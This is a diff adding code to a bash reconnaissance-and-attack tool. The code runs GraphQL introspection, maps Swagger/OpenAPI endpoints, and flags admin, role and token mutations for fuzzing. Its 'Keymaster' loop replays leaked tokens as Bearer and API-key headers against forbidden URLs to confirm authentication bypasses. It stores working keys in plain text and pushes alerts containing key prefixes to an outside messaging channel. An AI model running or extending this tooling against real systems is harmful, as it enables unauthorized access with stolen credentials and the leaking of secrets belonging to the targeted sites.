@@ -195,5 +195,135 @@ phase_api_intel() {
     # Cleanup bodies (optional — preserve for audit)
     # rm -rf "$bodies_dir" 2>/dev/null || true
 
+    # ─── PIPELINE SYNCHRONIZATION: Bridge 5 (API/GraphQL Deep Extractor) ───
+    local crawl_res="${TARGET_DIR}/CRAWL_results.txt"
+    local intel_dir="${TARGET_DIR}/intelligence"
+    local param_urls="${TARGET_DIR}/websites/parameterized_urls.txt"
+    
+    if [[ -s "$crawl_res" ]]; then
+        log INFO "Bridge 5: Scanning corpus for GraphQL and OpenAPI endpoints..."
+        
+        # 1. GraphQL Introspection
+        local graphql_endpoints
+        graphql_endpoints=$(grep -iE '/graphql(\?|$)' "$crawl_res" 2>/dev/null | sort -u || true)
+        
+        if [[ -n "$graphql_endpoints" ]]; then
+            local gql_schema="${intel_dir}/graphql_schema.json"
+            while read -r gql_url; do
+                [[ -z "$gql_url" ]] && continue
+                log INFO "Introspecting GraphQL endpoint: $gql_url"
+                
+                # Standard Apollo Introspection Query
+                local query='{"query":"\n    query IntrospectionQuery {\n      __schema {\n        queryType { name }\n        mutationType { name }\n        subscriptionType { name }\n        types {\n          ...FullType\n        }\n      }\n    }\n\n    fragment FullType on __Type {\n      kind\n      name\n      fields(includeDeprecated: true) {\n        name\n        args {\n          name\n        }\n      }\n    }","variables":{}}'
+                
+                curl -s -X POST -H "Content-Type: application/json" -H "User-Agent: ${ua:-Mozilla/5.0}" ${GHOST_HEADER_FLAGS:-} -d "$query" "$gql_url" --connect-timeout 10 --max-time 15 > "$gql_schema" 2>/dev/null || true
+                
+                if [[ -s "$gql_schema" ]] && grep -q "__schema" "$gql_schema" 2>/dev/null; then
+                    log OK "GraphQL schema extracted to $gql_schema"
+                    
+                    # Logic Flaw Hunter: Search Mutations for high-value targets
+                    if command -v jq &>/dev/null; then
+                        local mutations
+                        mutations=$(jq -r '.data.__schema.types[] | select(.name == "Mutation") | .fields[]?.name' "$gql_schema" 2>/dev/null | grep -v '^null$' || true)
+                        
+                        if echo "$mutations" | grep -qiE 'admin|role|password|email|secret|token|config'; then
+                            log CRITICAL "High-Value GraphQL Mutations Discovered!"
+                            tg_send "🔥 <b>CRITICAL API LOGIC</b> 🔥%0AGraphQL Mutations found containing sensitive fields (admin, role, token, etc).%0AURL: <code>${gql_url}</code>" "ALERT"
+                        fi
+                        
+                        # Add to fuzzing queue
+                        if [[ -n "$mutations" ]]; then
+                            while read -r m; do
+                                [[ -n "$m" ]] && echo "${gql_url}?mutation=${m}=FUZZ" >> "$param_urls"
+                            done <<< "$mutations"
+                        fi
+                    fi
+                fi
+            done <<< "$graphql_endpoints"
+        fi
+        
+        # 2. Swagger/OpenAPI Extraction
+        local swagger_endpoints
+        swagger_endpoints=$(grep -iE '/(swagger|openapi)\.json(\?|$)' "$crawl_res" 2>/dev/null | sort -u || true)
+        
+        if [[ -n "$swagger_endpoints" ]]; then
+            local api_map="${intel_dir}/api_map.txt"
+            while read -r swag_url; do
+                [[ -z "$swag_url" ]] && continue
+                log INFO "Parsing Swagger/OpenAPI definition: $swag_url"
+                local swag_tmp="/tmp/crimson_swagger_$$.json"
+                curl -s -L -H "User-Agent: ${ua:-Mozilla/5.0}" ${GHOST_HEADER_FLAGS:-} "$swag_url" --connect-timeout 10 --max-time 15 > "$swag_tmp" 2>/dev/null || true
+                
+                if command -v jq &>/dev/null && jq -e '.paths' "$swag_tmp" &>/dev/null; then
+                    local base_api
+                    base_api=$(echo "$swag_url" | sed -E 's|/[^/]+\.json.*||')
+                    
+                    jq -r '.paths | to_entries[] | .key as $path | .value | to_entries[] | .key as $method | "\($method | ascii_upcase) \($path)"' "$swag_tmp" >> "$api_map" 2>/dev/null || true
+                    
+                    # Logic Flaw Hunter for REST
+                    local sensitive_endpoints
+                    sensitive_endpoints=$(jq -r '.paths | to_entries[] | .key as $path | .value | to_entries[] | select(.key=="post" or .key=="put") | select(.value | tostring | test("(?i)admin|role|password|email|secret|token|config")) | "\($path)"' "$swag_tmp" 2>/dev/null || true)
+                    
+                    if [[ -n "$sensitive_endpoints" ]]; then
+                        log CRITICAL "High-Value REST Endpoints Discovered!"
+                        tg_send "🔥 <b>CRITICAL API LOGIC</b> 🔥%0A REST endpoints found accepting sensitive parameters (admin, role, token, etc).%0AURL: <code>${swag_url}</code>" "ALERT"
+                    fi
+                    
+                    # Filter paths correctly, stripping host to only get path, then appending to base
+                    local endpoints
+                    endpoints=$(jq -r '.paths | keys[]' "$swag_tmp" 2>/dev/null || true)
+                    while read -r epath; do
+                        [[ -z "$epath" ]] && continue
+                        echo "${base_api}${epath}?id=FUZZ" >> "$param_urls"
+                    done <<< "$endpoints"
+                    
+                    log OK "Swagger mapped to $api_map"
+                fi
+                rm -f "$swag_tmp" 2>/dev/null || true
+            done <<< "$swagger_endpoints"
+        fi
+        
+        if [[ -f "$param_urls" ]]; then
+            sort -u -o "$param_urls" "$param_urls" 2>/dev/null || true
+        fi
+    fi
+
+    # ─── PIPELINE SYNCHRONIZATION: Bridge 2 (The Keymaster Loop) ───
+    if [[ -s "$shadow_keys" && -s "$error_urls" ]]; then
+        log INFO "Bridge 2: Testing discovered shadow keys against restricted 401/403 endpoints..."
+        local bypass_out="${TARGET_DIR}/vulnerabilities/validated_auth_bypasses.txt"
+        mkdir -p "${TARGET_DIR}/vulnerabilities" 2>/dev/null || true
+        
+        while IFS= read -r key_line; do
+            [[ -z "$key_line" ]] && continue
+            
+            # Extract just the raw token from the line e.g., "[JWT_TOKEN] token (source: ...)"
+            local raw_key
+            raw_key=$(echo "$key_line" | sed -E 's/^\[[^]]+\] //; s/ \(source: .*\)$//' | tr -d '"'\'' ')
+            [[ -z "$raw_key" ]] && continue
+
+            # Test this key against all 401/403 URLs using httpx (-mc 200 matches OK responses)
+            local bypass_results
+            bypass_results=$("${HTTPX_BIN:-httpx}" -l "$error_urls" -silent -mc 200 -status-code -H "Authorization: Bearer $raw_key" -H "x-api-key: $raw_key" 2>/dev/null || true)
+            
+            if [[ -n "$bypass_results" ]]; then
+                while IFS= read -r bypass_line; do
+                    [[ -z "$bypass_line" ]] && continue
+                    local bypassed_url
+                    bypassed_url=$(echo "$bypass_line" | awk '{print $1}')
+                    
+                    log CRITICAL "SHADOW KEY VALIDATED: 403 Bypassed on ${bypassed_url}"
+                    echo "[CRITICAL] KEY: ${raw_key} | URL: ${bypassed_url}" >> "$bypass_out"
+                    
+                    tg_send "🚨 <b>SHADOW KEY VALIDATED</b> 🚨%0ATarget: <code>${TARGET}</code>%0AURL Bypassed: <code>${bypassed_url}</code>%0AKey: <code>${raw_key:0:20}...</code>" "ALERT"
+                done <<< "$bypass_results"
+            fi
+        done < "$shadow_keys"
+        
+        if [[ -f "$bypass_out" && -s "$bypass_out" ]]; then
+            hud_event "!" "Bridge 2 (Keymaster) confirmed active auth bypasses! See ${bypass_out}"
+        fi
+    fi
+
     log OK "API Intel phase complete. (${total_findings} findings in $(($(date +%s) - PHASE_START_TIME))s)"
 }
